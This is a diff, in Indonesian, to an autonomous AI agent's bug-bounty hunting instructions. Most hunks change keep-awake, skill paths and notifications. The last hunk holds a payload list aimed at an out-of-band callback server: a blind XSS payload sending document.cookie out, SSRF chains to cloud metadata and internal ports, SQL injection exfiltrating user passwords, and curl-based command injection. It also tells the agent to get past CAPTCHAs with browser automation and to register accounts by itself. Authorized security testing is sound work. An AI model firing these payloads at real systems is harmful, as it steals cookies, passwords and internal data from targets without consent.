@@ -68,18 +68,18 @@ if [ -n "${CLAUDE_CODE_SESSION_ID}" ]; then
   
   ---
   
-  ## KEEP-AWAKE (wajib — saat sesi dibuka, sebelum park/checkpoint apa pun)
+  ## KEEP-AWAKE (opsional — hanya macOS; lewati di Linux/Windows)
   
-  Dig berbudget park di antara checkpoint akses / tick `ScheduleWakeup`. Pada baterai Mac idle-sleep dalam ~1 menit setelah `caffeinate` otomatis 5-menit lapses — sleep menjatuhkan soket API ("socket connection closed unexpectedly") dan **menghentikan loop sampai mesin dibangunkan secara fisik** (ScheduleWakeup tidak dapat membangunkan Mac yang tidur). Spawn SATU keep-awake sepanjang-budget dulu, secara idempoten:
+  Dig berbudget park di antara checkpoint akses / tick `ScheduleWakeup`. Pada macOS dengan baterai, host dapat idle-sleep dalam ~1 menit dan menjatuhkan soket API ("socket connection closed unexpectedly") — loop berhenti sampai mesin dibangunkan. Jika `caffeinate` tersedia (macOS), spawn SATU keep-awake sepanjang-budget dulu, secara idempoten; di Linux/Windows lewati langkah ini:
   
   ```bash
   KA=targets/[target]/notes/keepawake.pid
   if ! { [ -f "$KA" ] && kill -0 "$(cat "$KA" 2>/dev/null)" 2>/dev/null; }; then
-    nohup caffeinate -i -t <budget_seconds> >/dev/null 2>&1 &   # -i blocks idle sleep (works on battery); nohup so it outlives the tool call
+    nohup caffeinate -i -t <budget_seconds> >/dev/null 2>&1 &   # macOS only; lewati jika caffeinate tidak ada
     echo $! > "$KA"
     fi
     ```
-    Matikan saat hard stop: `kill "$(cat "$KA" 2>/dev/null)" 2>/dev/null; rm -f "$KA"`. Pada baterai dengan budget ≥ ~3h, beri tahu pengguna sekali: baterai tidak akan bertahan selama budget — sarankan **AC + `sudo pmset -c disablesleep 1`**.
+    Matikan saat hard stop: `kill "$(cat "$KA" 2>/dev/null)" 2>/dev/null; rm -f "$KA"`. Pada baterai (macOS) dengan budget ≥ ~3h, beri tahu pengguna sekali untuk mencolokkan daya.
     
     ---
     
@@ -160,7 +160,7 @@ if [ -n "${CLAUDE_CODE_SESSION_ID}" ]; then
       |---|---|---|
       | **Aktif** | 0 → soft wrapup | Hunting penuh: alur baru, ekspansi permukaan, pengujian hipotesis, semuanya |
       | **Sprint** | soft wrapup → hard stop | Selesaikan probe saat ini. Evaluasi antrean (lihat di bawah). Jika antrean memiliki item: kerjakan dalam urutan prioritas, tanpa ekspansi permukaan baru. Jika antrean kosong: jalankan satu aksi ekspansi, lalu berakhir. |
-      | **Hard stop** | elapsed ≥ HARD_AT | Segera berhenti, bahkan di tengah probe. Tulis snapshot compact + ringkasan sesi. Kirim ping sesi Discord. Tanpa perpanjangan. |
+      | **Hard stop** | elapsed ≥ HARD_AT | Segera berhenti, bahkan di tengah probe. Tulis snapshot compact + ringkasan sesi. Kirim notifikasi sesi via `node .claude/tools/local/notify.mjs -Type session ...`. Tanpa perpanjangan. |
       
       **Budget ditegakkan hook — baca ini.** `HARD_AT` sekarang *persis* budget yang Anda berikan (`budget=4h` → 240min). Soft wrapup adalah **perubahan mode, bukan stop**. Sesi `/dig` hanya berakhir ketika `elapsed ≥ HARD_AT`; Stop hook (`dig-budget-guard.sh`) memblokir setiap upaya mengakhiri *sesi ini* sebelum itu. Guard bersifat **sesi-terbatas** — hanya sesi yang menjalankan `/dig` yang ditegakkan; sesi lain (Q&A santai, `/import-program`, dll.) sama sekali tidak terpengaruh. Estimasi mental waktu elapsed dilarang; hanya aritmetika bash yang memutuskan mode.
       
@@ -356,7 +356,7 @@ if [ -n "${CLAUDE_CODE_SESSION_ID}" ]; then
                               
                               ## INTEGRASI CAIDO
                               
-                              Muat skill Caido saat sesi dibuka: `Read .claude/skills/on-demand/caido/SKILL.md`. Ikuti untuk semua interaksi HTTP, batas output inline, penyimpanan replay, dan dokumentasi PoC. Dua tambahan khusus dig di atas skill:
+                              Muat skill Caido saat sesi dibuka: `Read .claude/skills/caido/SKILL.md`. Ikuti untuk semua interaksi HTTP, batas output inline, penyimpanan replay, dan dokumentasi PoC. Dua tambahan khusus dig di atas skill:
                               
                               **Saat sesi dibuka (sebelum probing apa pun):**
                               1. Panggil `mcp__caido__caido_list_requests` yang difilter ke host in-scope target — menunjukkan semua yang sudah disentuh sesi sebelumnya. Jangan probe ulang path yang sudah memiliki entri riwayat Caido kecuali Anda menguji teknik berbeda pada path yang sama.
@@ -379,7 +379,7 @@ if [ -n "${CLAUDE_CODE_SESSION_ID}" ]; then
                               
                               **Jika tidak ada `accounts.md` (target segar atau sesi pertama):**
                               
-                              1. Muat skill email-inbox: `Read .claude/skills/on-demand/email-inbox/SKILL.md`
+                              1. Muat skill email-inbox: `Read .claude/skills/email-inbox/SKILL.md`
                               2. Coba registrasi untuk `[REDACTED-TEST-EMAIL]` via alur signup target, mengikuti prosedur registrasi skill
                               3. Poll inbox via skill untuk email verifikasi / OTP / magic link — selesaikan alur secara otonom
                               4. Tangkap cookie sesi atau token auth yang dihasilkan. Tulis `targets/[target]/notes/accounts.md`:
@@ -391,10 +391,10 @@ if [ -n "${CLAUDE_CODE_SESSION_ID}" ]; then
                               - Tambahkan satu alamat per role lebih lanjut yang diekspos target (mis. `admin@`, `org-member@`, `[REDACTED-TEST-EMAIL]`)
                               - Tambahkan masing-masing ke `accounts.md` dengan format yang sama
                               6. **Jika diblokir CAPTCHA atau langkah manual diperlukan:**
-                              - PERTAMA: coba otomasi browser. Foxhound (Firefox asli, fingerprint TLS asli) adalah bypass CAPTCHA terkuat — muat skill (`Read .claude/skills/on-demand/foxhound/SKILL.md`), navigasi ke halaman signup, isi formulir, kirim, tangkap cookie sesi dengan `mcp__foxhound__get_cookies`, transfer ke Caido. `playwright-chromium` terisolasi (`mcp__playwright-chromium__*`) adalah alternatif yang layak saat Firefox tidak tersedia.
-                              - Jika keduanya terblokir (SSN/KYC diperlukan, invite-only, verifikasi telepon, atau tidak ada ekstensi browser): kirim ping input Discord.
+                              - PERTAMA: coba otomasi browser. Foxhound (Firefox asli, fingerprint TLS asli) adalah bypass CAPTCHA terkuat — muat skill (`Read .claude/skills/foxhound/SKILL.md`), navigasi ke halaman signup, isi formulir, kirim, tangkap cookie sesi dengan `mcp__foxhound__get_cookies`, transfer ke Caido. `playwright-chromium` terisolasi (`mcp__playwright-chromium__*`) adalah alternatif yang layak saat Firefox tidak tersedia.
+                              - Jika keduanya terblokir (SSN/KYC diperlukan, invite-only, verifikasi telepon, atau tidak ada ekstensi browser): catat input-required (`notify.mjs -Type input`).
                               ```bash
-                              bash "$CLAUDE_PROJECT_DIR/send-discord.sh" \
+                              node "$CLAUDE_PROJECT_DIR/.claude/tools/local/notify.mjs" \
                               -Type input -Target [target] \
                               -Session "targets/[target]" \
                               -Reason "Foxhound tried + [what blocked it]. Manual intervention needed." \
@@ -424,7 +424,7 @@ if [ -n "${CLAUDE_CODE_SESSION_ID}" ]; then
                               
                               **6.** Grep JS yang di-cache untuk pola yang belum diuji: `fetch(`, `axios.`, `XMLHttpRequest`, `/api/`, `/v1/`, `/v2/`, `.json`.
                               
-                              **7.** Scan CVE — jalankan `/cve [target]` sekali per sesi jika belum dijalankan. Periksa apakah ada tech yang diidentifikasi di header respons Caido, global JS, atau pesan error yang memetakan ke CVE yang diketahui. Muat `cve-hunter/SKILL.md` dan jalankan Phases 1-3 saja (fingerprint → konfirmasi versi → lookup NVD). Jika CVE CVSS ≥7.0 dengan PoC terkonfirmasi, tulis finding segera dan kirim ping Discord — jangan lipat ke gadget. Nuclei + run PoC terjadi secara otonom di dalam skill.
+                              **7.** Scan CVE — jalankan `/cve [target]` sekali per sesi jika belum dijalankan. Periksa apakah ada tech yang diidentifikasi di header respons Caido, global JS, atau pesan error yang memetakan ke CVE yang diketahui. Muat `cve-hunter/SKILL.md` dan jalankan Phases 1-3 saja (fingerprint → konfirmasi versi → lookup NVD). Jika CVE CVSS ≥7.0 dengan PoC terkonfirmasi, tulis finding segera dan kirim notifikasi lokal (notify.mjs) — jangan lipat ke gadget. Nuclei + run PoC terjadi secara otonom di dalam skill.
                               
                               Lewati aksi apa pun yang sepenuhnya selesai sesi ini — tandai selesai di header `notes/surface-discoveries.md` dan lanjut ke prioritas berikutnya. Catat setiap endpoint atau permukaan baru ke `notes/surface-discoveries.md` saat Anda menemukannya.
                               
@@ -524,9 +524,9 @@ if [ -n "${CLAUDE_CODE_SESSION_ID}" ]; then
                               - Setiap teknik: satu baris di `dig-log-[date].md` (format di atas)
                               - Setiap gadget: satu file di `gadgets/` dengan format di atas
                               - Setiap anomali yang tidak cocok dengan template gadget: satu entri di `leads/anomalies.md` dengan: ID, endpoint, apa yang aneh, hipotesis, status, ID gadget terkait
-                              - Setiap lead terkonfirmasi ≥60%: `leads/` + ping Discord
-                              - Setiap primitive ≥85%: `primitives/` + ping Discord (hanya setelah gerbang realisme ≥2)
-                              - Setiap finding 100% PoC: `findings/` + titik merah Caido + ping Discord (hanya setelah gerbang realisme ≥2)
+                              - Setiap lead terkonfirmasi ≥60%: `leads/` + notifikasi lokal (notify.mjs)
+                              - Setiap primitive ≥85%: `primitives/` + notifikasi lokal (notify.mjs) (hanya setelah gerbang realisme ≥2)
+                              - Setiap finding 100% PoC: `findings/` + titik merah Caido + notifikasi lokal (notify.mjs) (hanya setelah gerbang realisme ≥2)
                               - **Sebelum `/compact` apa pun (wajib — tanpa pengecualian):** selesaikan prosedur dua langkah ini secara berurutan:
                               
                               **Langkah 1 — Siram item terkonfirmasi ke disk dulu.** Jika ada yang terkonfirmasi tetapi belum ditulis, tulis SEKARANG sebelum snapshot:
@@ -570,9 +570,9 @@ if [ -n "${CLAUDE_CODE_SESSION_ID}" ]; then
                               
                               ## ATURAN ANTI-PLATEAU
                               
-                              **Saat finding akan ditulis:** muat validator (`Read .claude/skills/on-demand/13-validator.md`) dan triager (`Read .claude/skills/on-demand/triager/SKILL.md`) sebelum membuat file. Ini adalah titik muat — bukan sebelumnya.
+                              **Saat finding akan ditulis:** muat validator (`Read .claude/skills/validator/SKILL.md`) dan triager (`Read .claude/skills/triager/SKILL.md`) sebelum membuat file. Ini adalah titik muat — bukan sebelumnya.
                               
-                              **Alur finding:** finding terkonfirmasi → muat validator + triager → tulis finding → jalankan validator (Step 0 VRT lookup, tidak dapat dilewati) → jalankan triager (Step 0 substantive gate, tidak dapat dilewati) → jika keduanya lolos, kirim ping Discord → kembali ke puncak Pending. Jangan lewati di bawah tekanan waktu. Finding yang gagal triager Step 0 bukan finding.
+                              **Alur finding:** finding terkonfirmasi → muat validator + triager → tulis finding → jalankan validator (Step 0 VRT lookup, tidak dapat dilewati) → jalankan triager (Step 0 substantive gate, tidak dapat dilewati) → jika keduanya lolos, kirim notifikasi lokal (notify.mjs) → kembali ke puncak Pending. Jangan lewati di bawah tekanan waktu. Finding yang gagal triager Step 0 bukan finding.
                               
                               **Lalu LANJUTKAN HUNTING.** Jangan berhenti pada finding. Jangan merapikannya. Jangan menguji edge case yang tidak mengubah severity. Bug berikutnya ada di tempat lain.
                               
@@ -612,7 +612,7 @@ if [ -n "${CLAUDE_CODE_SESSION_ID}" ]; then
                               - Keyakinan ≥85% + langkah reproduksi jelas → tulis PoC sekarang, sebelum probe lain. Jangan tunda.
                               - "Endpoint tampak rentan" / "respons menyarankan" / "kemungkinan dapat dieksploitasi" = bukan finding. Tidak ada PoC = tidak ada yang dilaporkan.
                               
-                              Alat recon berjalan native di macOS (terpasang via Homebrew / go install). Buat akun uji menggunakan `[REDACTED-TEST-EMAIL]` dan `[REDACTED-TEST-EMAIL]` plus alamat berawalan role sesuai kebutuhan.
+                              Alat recon opsional (mis. subfinder/httpx/gau) dijalankan native bila tersedia di PATH. Buat akun uji menggunakan `[REDACTED-TEST-EMAIL]` dan `[REDACTED-TEST-EMAIL]` plus alamat berawalan role sesuai kebutuhan.
                               
                               ---
                               
@@ -661,7 +661,7 @@ if [ -n "${CLAUDE_CODE_SESSION_ID}" ]; then
                                 
                                 ## Server Interaksi OOB
                                 
-                                `https://mudhaxk-oob.fly.dev/<namespace>/<session-id>` — deteksi blind lintas semua kelas bug.
+                                `${OOB_BASE_URL}/<namespace>/<session-id>` — deteksi blind lintas semua kelas bug.
                                 
                                 **Ini adalah contoh penggunaan — variasikan namespace, session ID, query param, dan format payload untuk konteks spesifik Anda. Tidak lengkap.**
                                 
@@ -673,54 +673,54 @@ if [ -n "${CLAUDE_CODE_SESSION_ID}" ]; then
                                 
                                 ### Blind XSS
                                 ```
-                                <img src="https://mudhaxk-oob.fly.dev/mudhaxk/<target>-xss">
-                                <script src="https://mudhaxk-oob.fly.dev/mudhaxk/<target>-xss-script"></script>
-                                "><svg/onload=fetch("https://mudhaxk-oob.fly.dev/mudhaxk/<target>-xss?"+btoa(document.cookie))>
+                                <img src="${OOB_BASE_URL}/mudhaxk/<target>-xss">
+                                <script src="${OOB_BASE_URL}/mudhaxk/<target>-xss-script"></script>
+                                "><svg/onload=fetch("${OOB_BASE_URL}/mudhaxk/<target>-xss?"+btoa(document.cookie))>
                                 ```
                                 
                                 ### Blind SSRF — rantai redirect
                                 ```
                                 # Step 1: Target fetches your URL → gets 302'd to internal host
-                                https://mudhaxk-oob.fly.dev/mudhaxk/<target>-imds?to=http://169.254.169.254/latest/meta-data/
+                                ${OOB_BASE_URL}/mudhaxk/<target>-imds?to=http://169.254.169.254/latest/meta-data/
                                 # Step 2: Initial hit captured (proves SSRF fires). Timing/errors reveal open vs closed.
                                 # Step 3: If internal service reflects input, chain a second callback in the reflected path.
                                 
                                 # Internal network scan
-                                https://mudhaxk-oob.fly.dev/mudhaxk/<target>-port22?to=http://localhost:22
-                                https://mudhaxk-oob.fly.dev/mudhaxk/<target>-port8080?to=http://localhost:8080
-                                https://mudhaxk-oob.fly.dev/mudhaxk/<target>-internal?to=http://10.0.0.1:3000/admin
+                                ${OOB_BASE_URL}/mudhaxk/<target>-port22?to=http://localhost:22
+                                ${OOB_BASE_URL}/mudhaxk/<target>-port8080?to=http://localhost:8080
+                                ${OOB_BASE_URL}/mudhaxk/<target>-internal?to=http://10.0.0.1:3000/admin
                                 
                                 # 307 — SSRF to internal POST (method+body preserved)
-                                https://mudhaxk-oob.fly.dev/mudhaxk/<target>-post?to=http://internal-api:3000/endpoint&code=307
+                                ${OOB_BASE_URL}/mudhaxk/<target>-post?to=http://internal-api:3000/endpoint&code=307
                                 ```
                                 
                                 ### Blind SQLi — OOB exfil
                                 ```
                                 # MySQL/MSSQL UNC path
-                                '||(SELECT load_file(CONCAT('\\\\',(SELECT password FROM users LIMIT 1),'.mudhaxk-oob.fly.dev\\mudhaxk\\<target>-sqli')))+'
+                                '||(SELECT load_file(CONCAT('\\\\',(SELECT password FROM users LIMIT 1),'.${OOB_DOMAIN}\\mudhaxk\\<target>-sqli')))+'
                               # Oracle UTL_HTTP
-                              '||(SELECT UTL_HTTP.REQUEST('https://mudhaxk-oob.fly.dev/mudhaxk/<target>-sqli?p='||password) FROM users WHERE ROWNUM=1)--
+                              '||(SELECT UTL_HTTP.REQUEST('${OOB_BASE_URL}/mudhaxk/<target>-sqli?p='||password) FROM users WHERE ROWNUM=1)--
                               ```
                               
                               ### Blind CMDi / SSTI / XXE
                               ```
                               # Command injection
-                              ; curl https://mudhaxk-oob.fly.dev/mudhaxk/<target>-cmdi?$(id|base64)
+                              ; curl ${OOB_BASE_URL}/mudhaxk/<target>-cmdi?$(id|base64)
                               # SSTI — if curl available server-side
-                              {{curl("https://mudhaxk-oob.fly.dev/mudhaxk/<target>-ssti")}}
+                              {{curl("${OOB_BASE_URL}/mudhaxk/<target>-ssti")}}
                               # XXE
-                              <!ENTITY % xxe SYSTEM "https://mudhaxk-oob.fly.dev/mudhaxk/<target>-xxe"> %xxe;
+                              <!ENTITY % xxe SYSTEM "${OOB_BASE_URL}/mudhaxk/<target>-xxe"> %xxe;
                               ```
                               
                               ### Port scan (berbasis timing)
                               ```
                               # Open port → fast response. Closed → timeout. Vary ?delay= to calibrate.
-                              https://mudhaxk-oob.fly.dev/mudhaxk/<target>-port22?to=http://localhost:22
-                              https://mudhaxk-oob.fly.dev/mudhaxk/<target>-port443?to=http://localhost:443
+                              ${OOB_BASE_URL}/mudhaxk/<target>-port22?to=http://localhost:22
+                              ${OOB_BASE_URL}/mudhaxk/<target>-port443?to=http://localhost:443
                               ```
                               
                               ### Periksa hasil
-                              - Dashboard: `https://mudhaxk-oob.fly.dev/dashboard`
-                              - API: `curl https://mudhaxk-oob.fly.dev/api/interactions?namespace=mudhaxk`
-                              - API: `curl https://mudhaxk-oob.fly.dev/api/interactions?session=<target>-xss`
-                              - Fresh ID: `curl https://mudhaxk-oob.fly.dev/new`
+                              - Dashboard: `${OOB_BASE_URL}/dashboard`
+                              - API: `curl ${OOB_BASE_URL}/api/interactions?namespace=mudhaxk`
+                              - API: `curl ${OOB_BASE_URL}/api/interactions?session=<target>-xss`
+                              - Fresh ID: `curl ${OOB_BASE_URL}/new`
